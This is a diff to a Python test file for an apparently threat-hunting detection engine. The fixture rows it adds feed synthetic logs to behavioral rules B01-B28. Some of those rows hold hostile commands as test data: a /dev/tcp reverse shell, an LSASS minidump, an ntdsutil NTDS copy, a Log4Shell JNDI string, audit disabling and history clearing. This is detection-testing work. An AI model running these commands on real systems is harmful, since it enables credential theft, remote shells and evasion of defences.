@@ -451,6 +451,7 @@ class TestLangGraphFramework(unittest.TestCase):
             self.assertIn("TA0005", pred["ta_physical_ids"])
             self.assertIn("TA0011", pred["ta_physical_ids"])
             self.assertLessEqual(ledger.summary()["total_cost_rmb"], 3.0)
+            hunter.evidence_store.close()
             ledger.close()
 
     def test_7_v7_dossier_sql_fixes_glm53_cache_and_flagship_routing(self) -> None:
@@ -779,6 +780,7 @@ class TestLangGraphFramework(unittest.TestCase):
             t_out = h2.node_triage_scout({})
             self.assertFalse(t_out["skip_investigation"])
             self.assertEqual(h2.evidence_store.latest_rev_id(), rev_before)
+            h2.evidence_store.close()
 
             # P1 #3: Behavioral A18/A19/A20 rules match novel IP 203.0.113.99 via self-signed IP-CN cert
             ur = json.loads((Path(__file__).resolve().parent.parent / "rules" / "curated" / "unified_rules.json").read_text(encoding="utf-8"))
@@ -946,30 +948,137 @@ class TestLangGraphFramework(unittest.TestCase):
             self.assertEqual(s_rec["app"], "sshd")
             self.assertEqual(s_rec["physical_record_id"], "pr-sys1")
 
-            # 6. P1: B01-B06 unified_rules.json behavioral SQL execution
-            ur = json.loads((rules_dir / "curated" / "unified_rules.json").read_text(encoding="utf-8"))
-            b_rules = [r for r in ur if r["title"].startswith(("B01 ", "B02 ", "B03 ", "B04 ", "B05 ", "B06 "))]
-            self.assertEqual(len(b_rules), 6)
+            # 6. P1: discover_unified_rules returns both unified_rules.json and behavioral_unified_rules.json (B01-B16)
+            from submission_agent.unified_engine import UnifiedZircoliteEngine
+            u_eng = UnifiedZircoliteEngine(ls_sys, root / "ue16", rules_dir=rules_dir)
+            u_rules_paths, _ = u_eng.discover_unified_rules()
+            self.assertEqual([p.name for p in u_rules_paths], ["unified_rules.json", "behavioral_unified_rules.json"])
+
+            b_rules = json.loads((rules_dir / "curated" / "behavioral_unified_rules.json").read_text(encoding="utf-8"))
+            self.assertEqual(len(b_rules), 28)
             bdb = root / "b_rules.db"
             bconn = sqlite3.connect(str(bdb))
             bconn.execute(
-                "CREATE TABLE logs (did TEXT, dsource TEXT, dhost TEXT, dkind TEXT, deid TEXT, dimg TEXT, dparent TEXT, dcmd TEXT, duser TEXT, dmethod TEXT, dstatus TEXT, dlogontype TEXT, dms INTEGER)"
+                "CREATE TABLE logs (did TEXT, dsource TEXT, dhost TEXT, dkind TEXT, deid TEXT, dimg TEXT, dparent TEXT, dcmd TEXT, dfile TEXT, dquery TEXT, duser TEXT, dmethod TEXT, dstatus TEXT, dlogontype TEXT, dsrcip TEXT, ddstip TEXT, ddport TEXT, dprotocol TEXT, dgrantedaccess TEXT, dticketenc TEXT, dorigbytes TEXT, drespbytes TEXT, dms INTEGER, dpid TEXT DEFAULT '', duri TEXT DEFAULT '', dsport TEXT DEFAULT '', dsensor TEXT DEFAULT '', duid TEXT DEFAULT '', dservice TEXT DEFAULT '', ddetails TEXT DEFAULT '')"
             )
-            bconn.execute("INSERT INTO logs VALUES ('b1_w','web','h1','web','','','','','','POST','200','',1000)")
-            bconn.execute("INSERT INTO logs VALUES ('b1_p','ecar','h1','start','','/bin/bash','nginx','bash -c id','','','','',2000)")
-            bconn.execute("INSERT INTO logs VALUES ('b2','ecar','h1','start','','rundll32.exe','','rundll32 comsvcs.dll, minidump 123 out.dmp','','','','',3000)")
-            bconn.execute("INSERT INTO logs VALUES ('b3','security','dc1','ad','4662','','','object access 1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','eviladmin','','','',4000)")
-            bconn.execute("INSERT INTO logs VALUES ('b4','ecar','lnx1','start','','/bin/bash','','bash -i >& /dev/tcp/1.2.3.4/4444 0>&1','','','','',5000)")
-            bconn.execute("INSERT INTO logs VALUES ('b5_l','security','srv1','login','4624','','','','admin','','','3',6000)")
-            bconn.execute("INSERT INTO logs VALUES ('b5_s','security','srv1','service_install','7045','','','c:\\temp\\svc.exe','','','','',6100)")
-            bconn.execute("INSERT INTO logs VALUES ('b6','security','srv1','audit','1102','','','','','','','',7000)")
+            def ins(did, dsource, dhost, dkind, deid, dimg, dparent, dcmd, dfile, dquery, duser, dmethod, dstatus, dlogontype, dsrcip, ddstip, ddport, dprotocol, dgrantedaccess, dticketenc, dorigbytes, drespbytes, dms, dpid='', duri='', dsport='', dsensor='', duid='', dservice='', ddetails=''):
+                bconn.execute(
+                    "INSERT INTO logs VALUES (?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?)",
+                    (did, dsource, dhost, dkind, deid, dimg, dparent, dcmd, dfile, dquery, duser, dmethod, dstatus, dlogontype, dsrcip, ddstip, ddport, dprotocol, dgrantedaccess, dticketenc, dorigbytes, drespbytes, dms, dpid, duri, dsport, dsensor, duid, dservice, ddetails),
+                )
+            # B01
+            ins('b1_w','web','h1','web','','','','','','','','POST','200','','','','','','','','','',1000)
+            ins('b1_p','ecar','h1','start','','/bin/bash','nginx','bash -c id','','','','','','','','','','','','','','',2000)
+            # B02
+            ins('b2','ecar','h1','start','','rundll32.exe','','rundll32 comsvcs.dll, minidump 123 out.dmp','','','','','','','','','','','','','','',3000)
+            # B03
+            ins('b3','security','dc1','ad','4662','','','object access 1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','','','eviladmin','','','','','','','','','','','',4000)
+            # B04
+            ins('b4','ecar','lnx1','start','','/bin/bash','','bash -i >& /dev/tcp/1.2.3.4/4444 0>&1','','','','','','','','','','','','','','',5000)
+            # B05
+            ins('b5_l','security','srv1','login','4624','','','','','','admin','','','3','','','','','','','','',6000)
+            ins('b5_s','security','srv1','service_install','7045','','','c:\\temp\\svc.exe','','','','','','','','','','','','','','',6100)
+            # B06
+            ins('b6','security','srv1','audit','1102','','','','','','','','','','','','','','','','','',7000)
+            # B07
+            ins('b7_l','security','srv2','login','4624','','','','','','admin','','','3','','','','','','','','',8000)
+            ins('b7_p','ecar','srv2','start','','c:\\windows\\system32\\powershell.exe','c:\\windows\\system32\\wbem\\wmiprvse.exe','powershell -c whoami','','','','','','','','','','','','','','',8100)
+            # B08
+            ins('b8_l','security','srv3','login','4624','','','','','','admin','','','3','','','','','','','','',9000)
+            ins('b8_t','security','srv3','sched_task','4698','','','schtasks /create /tn evil','','','','','','','','','','','','','','',9100)
+            # B09
+            for fi in range(5):
+                ins(f"b9_f{fi}",'syslog','lnx2','login_fail','','','','','','','','','','','198.51.100.77','','','','','','','',10000 + fi * 100)
+            ins('b9_ok','syslog','lnx2','login','','','','','','','root','','','','198.51.100.77','','','','','','','',11000)
+            # B10
+            ins('b10','sysmon','wks1','access','10','c:\\temp\\dump.exe','','','c:\\windows\\system32\\lsass.exe','','','','','','','','','','0x1410','','','',12000)
+            # B11 (Kerberoasting burst: >=4 distinct SPNs in 60s)
+            ins('b11','security','dc1','kerberos_tgs','4769','','','','mssqlsvc/db.corp:1433','','alice','','','','10.0.0.50','','','','','0x17','','',13000, dservice='mssqlsvc/db.corp:1433')
+            ins('b11_2','security','dc1','kerberos_tgs','4769','','','','http/web.corp','','alice','','','','10.0.0.50','','','','','0x17','','',13100, dservice='http/web.corp')
+            ins('b11_3','security','dc1','kerberos_tgs','4769','','','','ftp/files.corp','','alice','','','','10.0.0.50','','','','','0x17','','',13200, dservice='ftp/files.corp')
+            ins('b11_4','security','dc1','kerberos_tgs','4769','','','','smtp/mail.corp','','alice','','','','10.0.0.50','','','','','0x17','','',13300, dservice='smtp/mail.corp')
+            ins('b11_5','security','dc1','kerberos_tgs','4769','','','','cifs/fs.corp','','alice','','','','10.0.0.50','','','','','0x17','','',13400, dservice='cifs/fs.corp')
+            # B12
+            ins('b12','ecar','dc1','start','','ntdsutil.exe','','ntdsutil "ac i ntds" ifm "create full c:\\temp" q q','','','','','','','','','','','','','','',14000)
+            # B13
+            ins('b13_x','zeek_x509','net1','x509','','','','','cn=203.0.113.88','cn=203.0.113.88','','','','','','','','','','','','',15000)
+            ins('b13_c','ecar','wks2','connect','','/tmp/implant','','','','','','','','','','203.0.113.88','443','tcp','','','','',15100)
+            # B14
+            ins('b14_p','ecar','lnx3','start','','/usr/bin/tar','','tar czf /tmp/out.tgz /etc','','','','','','','','','','','','','','',16000)
+            ins('b14_z','zeek_conn','net1','conn','','','','','','','','','','','','198.51.100.88','443','tcp','','','9000000','10000',16500)
+            # B15
+            ins('b15','bash_history','lnx3','bash','','','','history -c','','','','','','','','','','','','','','',17000)
+            # B16
+            ins('b16','ecar','lnx3','write','','','','','/etc/systemd/system/evil.service','','','','','','','','','','','','','',18000)
+            # B17 (G01) - uses b7_l & b7_p plus explicit b17_l/b17_p
+            ins('b17_l','security','srv17','login','4624','','','','','','bob','','','10','10.1.2.3','','','','','','','',19000)
+            ins('b17_p','sysmon','srv17','start','1','c:\\windows\\system32\\cmd.exe','c:\\windows\\system32\\wbem\\wmiprvse.exe','cmd /c whoami','','','','','','','','','','','','','','',19100)
+            # B18 (G02)
+            ins('b18_l','syslog','lnx18','login','','','','accepted publickey for ops from 10.9.9.9 port 22','','','ops','','','','10.9.9.9','','','','','','','',20000)
+            ins('b18_p','ecar','lnx18','start','','/tmp/payload','','/tmp/payload','','','','','','','','','','','','','','',20100)
+            # B20 (G06) - uses b1_w/b1_p + explicit GET jndi
+            ins('b20_h','zeek_http','net1','http','','','','','','',' ','get','200','','10.0.0.5','198.51.100.20','80','','','','','',21000, duri='/app?x=${jndi:ldap://evil/a}')
+            ins('b20_c','ecar','web20','connect','','/usr/bin/java','','','','','','','','','198.51.100.20','','','','','','','',21050)
+            ins('b20_p','ecar','web20','start','','/bin/sh','/usr/bin/java','sh -c id','','','','','','','','','','','','','','',21100)
+            # B21 (G07)
+            ins('b21_w','ecar','web21','write','','/usr/sbin/nginx','','','/var/www/html/shell.php','','','','','','','','','','','','','',22000)
+            ins('b21_h','web','web21','web','','','','','','','','get','200','','','','','','','','','',22100, duri='/shell.php')
+            # B22 (G10)
+            ins('b22_f','ecar','wks22','read','','/tmp/exfil','','','/home/user/secret.zip','','','','','','','','','','','','','',23000, dpid='222')
+            ins('b22_c','ecar','wks22','connect','','/tmp/exfil','','','','','','','','','10.0.0.22','203.0.113.22','8443','tcp','','','','',23100, dpid='222', dsport='54321')
+            ins('b22_z','zeek_conn','net1','conn','','','','','','','','','','','10.0.0.22','203.0.113.22','8443','tcp','','','600000','1000',23200, dsport='54321')
+            # B23 (G11)
+            ins('b23_w','sysmon','wks23','write','11','','','','c:\\users\\public\\evil.dll','','','','','','','','','','','','','',24000)
+            ins('b23_l','sysmon','wks23','load','7','','','','c:\\users\\public\\evil.dll','','','','','','','','','','','','','',24100)
+            # B24 (G12 incremental)
+            ins('b24_a','ecar','wks24','start','','auditpol.exe','','auditpol /set /category:* /success:disable','','','','','','','','','','','','','','',25000)
+            ins('b24_r','ecar','wks24','regset','','','','','hklm\\software\\microsoft\\windows defender\\exclusions\\paths\\c:\\temp','','','','','','','','','','','','','',25100)
+            # B25 (G13a)
+            ins('b25','sysmon','wks25','regset','13','','','','hklm\\software\\microsoft\\windows\\currentversion\\run\\updater','','','','','','','','','','','','','',26000, ddetails='c:\\users\\public\\updater.exe')
+            # B26 (G13b)
+            ins('b26','security','wks26','sched_task','4698','','','c:\\programdata\\task.exe','','','','','','','','','','','','','','',27000)
+            # B27 (G14) & B28 (G15)
+            ins('b27_w','sysmon','wks27','write','11','c:\\program files\\google\\chrome\\application\\chrome.exe','','','c:\\users\\alice\\downloads\\drop.exe','','','','','','','','','','','','','',28000)
+            ins('b27_s','sysmon','wks27','start','1','c:\\users\\alice\\downloads\\drop.exe','c:\\program files\\google\\chrome\\application\\chrome.exe','','','','','','','','','','','','','','','',28100, dpid='2700')
+            ins('b27_p','sysmon','wks27','write','11','c:\\users\\alice\\downloads\\drop.exe','','','c:\\users\\alice\\appdata\\roaming\\microsoft\\windows\\start menu\\programs\\startup\\evil.lnk','','','','','','','','','','','','','',28200, dpid='2700')
+            ins('b27_c','sysmon','wks27','connect','3','c:\\users\\alice\\downloads\\drop.exe','','','','','','','','','10.0.0.27','203.0.113.27','443','tcp','','','','',28300, dpid='2700', dsport='51234')
+            ins('b28_z','zeek_conn','net1','conn','','','','','','','','','','','10.0.0.27','203.0.113.27','443','tcp','','','','',28400, dsport='51234', dsensor='s1', duid='Cdrop27')
+            ins('b28_h','zeek_http','net1','http','','','','','','','','','','','','','','','','','','',28500, dsensor='s1', duid='Cdrop27')
             bconn.commit()
+
             b_matched = set()
             for r in b_rules:
                 for row in bconn.execute(r["rule"][0]).fetchall():
                     b_matched.add(row[0])
             bconn.close()
-            self.assertEqual(b_matched, {"b1_w", "b2", "b3", "b4", "b5_s", "b6"})
+            expected_b = {
+                "b1_w", "b2", "b3", "b4", "b5_s", "b6", "b7_p", "b8_t", "b9_ok",
+                "b10", "b11", "b11_2", "b11_3", "b11_4", "b11_5", "b12", "b13_c", "b14_z", "b15", "b16",
+                "b17_l", "b17_p", "b18_l", "b18_p",
+                "b20_h", "b20_p", "b21_w", "b21_h", "b22_z", "b23_w", "b23_l",
+                "b24_a", "b24_r", "b25", "b26",
+                "b27_s", "b27_p", "b27_c", "b28_z", "b28_h",
+            }
+            self.assertEqual(b_matched, expected_b)
+
+            # Verify ddetails extraction on Sysmon EID 13 & sigma_high_precision routing (26 rules)
+            import xml.etree.ElementTree as ET
+            from submission_agent.unified_engine import _parse_windows_xml_event
+            ev_xml = ET.fromstring(
+                '<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">'
+                '<System><Channel>Microsoft-Windows-Sysmon/Operational</Channel><EventID>13</EventID>'
+                '<TimeCreated SystemTime="2024-01-01T00:00:00Z"/><Computer>WKS25</Computer></System>'
+                '<EventData><Data Name="TargetObject">HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater</Data>'
+                '<Data Name="Details">C:\\Users\\Public\\updater.exe</Data></EventData></Event>'
+            )
+            parsed_ev = _parse_windows_xml_event(ev_xml, "sysmon")
+            self.assertEqual(parsed_ev.get("ddetails"), "C:\\Users\\Public\\updater.exe")
+            hp_rules = json.loads((rules_dir / "curated" / "sigma_high_precision.json").read_text(encoding="utf-8"))
+            self.assertEqual(len(hp_rules), 26)
+            hp_by_id = {r["id"]: r for r in hp_rules}
+            self.assertEqual(hp_by_id["9377a203-6aa2-401f-9ce1-b52a60582d02"]["logsource"], {"product": "zeek", "service": "files"})
+            self.assertEqual(hp_by_id["9377a203-6aa2-401f-9ce1-b52a60582d03"]["logsource"], {"product": "zeek", "service": "files"})
+            self.assertEqual(hp_by_id["9377a203-6aa2-401f-9ce1-b52a60582d04"]["logsource"], {"product": "zeek", "service": "x509"})
 
     def test_11_v15_structured_micro_kb(self) -> None:
         from submission_agent.attack_kb import lookup_tactic_guidance
@@ -1046,6 +1155,101 @@ class TestLangGraphFramework(unittest.TestCase):
             self.assertTrue(any(f["signal"] == "ad_object_guid" and f["ta"] == "TA0006" for f in items_by_did["pr-0003"]))
             self.assertTrue(any(f["signal"] == "security_event_id" and f["event_id"] == "4662" for f in items_by_did["pr-0003"]))
             self.assertTrue(any(f["signal"] == "zeek_conn_state" and f["state"] == "S0" for f in items_by_did["pr-0004"]))
+
+    def test_12_v17_review_bugfixes(self) -> None:
+        from submission_agent import runner as runner_mod
+        from submission_agent.evidence_store import EvidenceStore
+        from submission_agent.incremental_predictor import build_and_validate_prediction
+        from submission_agent.langgraph_agent import LangGraphThreatHunter
+        from submission_agent.llm_client import CompetitionLLMClient
+        from submission_agent.local_tools import LocalToolExecutor, ProvenanceGraph
+        from submission_agent.log_store import ScenarioLogStore
+
+        # 1. P1 #1: Default budget cap respects README's 5.0 RMB limit even for >= 4 scenarios
+        self.assertLessEqual(runner_mod.AGENT_MAX_COST_RMB, 5.0)
+
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td)
+            _, idx_p, data_d = _create_synthetic_scenario(root)
+            ls = ScenarioLogStore("v17_fix", idx_p, data_d)
+            ev = EvidenceStore(root / "ev17.db", scenario_id="v17_fix", run_id="r17")
+
+            # 2. P1 #2: Retracting the last confirmed evidence must NOT be resurrected via TA claims
+            ev.apply_patch_ops(
+                op_id="op_c1",
+                actor="chain_investigator",
+                ops=[
+                    {"op": "confirm_ev", "ev_ids": ["pr-0001"], "reason": "init"},
+                    {"op": "set_ta", "ta": "TA0002", "top_ev_ids": ["pr-0001"], "reason": "exec"},
+                ],
+                valid_did_checker=lambda d: d in ls.id_to_loc,
+            )
+            ev.apply_patch_ops(
+                op_id="op_r1",
+                actor="precision_auditor",
+                ops=[{"op": "retract_ev", "ev_ids": ["pr-0001"], "reason": "benign"}],
+                valid_did_checker=lambda d: d in ls.id_to_loc,
+            )
+            pred_after_retract, _ = build_and_validate_prediction(evidence_store=ev, log_store=ls)
+            self.assertEqual(pred_after_retract["physical_id_set"], [])
+            self.assertEqual(pred_after_retract["ta_physical_ids"], {})
+
+            # 3. P1 #3 + P2 #5: SQL cache preserves case-sensitive literals & SELECT DISTINCT preserves projection
+            udb = root / "u17.db"
+            conn = sqlite3.connect(str(udb))
+            conn.execute("CREATE TABLE logs (did TEXT, dhost TEXT, duid TEXT)")
+            conn.execute("INSERT INTO logs VALUES ('pr-0001', 'wks-01', 'AbC')")
+            conn.execute("INSERT INTO logs VALUES ('pr-0002', 'wks-01', 'abc')")
+            conn.commit()
+            conn.close()
+            pg = ProvenanceGraph(None)
+            ex = LocalToolExecutor(
+                log_store=ls,
+                evidence_store=ev,
+                db_path=udb,
+                provenance_graph=pg,
+                available_columns=["did", "dhost", "duid"],
+            )
+            out1, _ = ex.execute("query_unified_sql", {"sql": "SELECT did FROM logs WHERE duid = 'AbC'"}, epoch=1, op_id="q1")
+            out2, _ = ex.execute("query_unified_sql", {"sql": "SELECT did FROM logs WHERE duid = 'abc'"}, epoch=1, op_id="q2")
+            r1 = json.loads(out1)
+            r2 = json.loads(out2)
+            self.assertFalse(r2.get("cache_hit", False))
+            self.assertNotEqual(r1["rows"][0]["ev_id"], r2["rows"][0]["ev_id"])
+
+            out_dist, _ = ex.execute("query_unified_sql", {"sql": "SELECT DISTINCT dhost FROM logs"}, epoch=1, op_id="q3")
+            r_dist = json.loads(out_dist)
+            self.assertEqual(r_dist["total_rows"], 1)
+            self.assertEqual(r_dist["rows"], [{"dhost": "wks-01"}])
+
+            # 4. P2 #4: Failed apply_patch_ops batch rolls back atomically (nothing leaks on later audit write)
+            with self.assertRaises(ValueError):
+                ev.apply_patch_ops(
+                    op_id="op_bad_batch",
+                    actor="chain_investigator",
+                    ops=[
+                        {"op": "confirm_ev", "ev_ids": ["pr-0002"], "reason": "should rollback"},
+                        {"op": "add_step", "step_id": "S99", "order_idx": "not_an_int", "ev_ids": ["pr-0002"]},
+                    ],
+                    valid_did_checker=lambda d: d in ls.id_to_loc,
+                )
+            ev.log_audit("unrelated_event", {"ok": True})
+            self.assertEqual(ev.list_evidence(status="confirmed", limit=None), [])
+            ev.close()
+
+            # 5. P2 #6: Expired deadline skips Stage 0 scans completely
+            hunter0 = LangGraphThreatHunter(
+                log_store=ls,
+                llm_client=CompetitionLLMClient(available_models=[]),
+                workdir=root / "h0",
+                run_id="r0",
+                time_budget_seconds=0.0,
+                deadline_monotonic=0.0,
+            )
+            st0 = hunter0.node_stage0({})
+            self.assertEqual(st0["done_reason"], "deadline_exhausted_before_stage0")
+            self.assertIsNone(hunter0.db_path)
+            hunter0.evidence_store.close()
 
 
 if __name__ == "__main__":
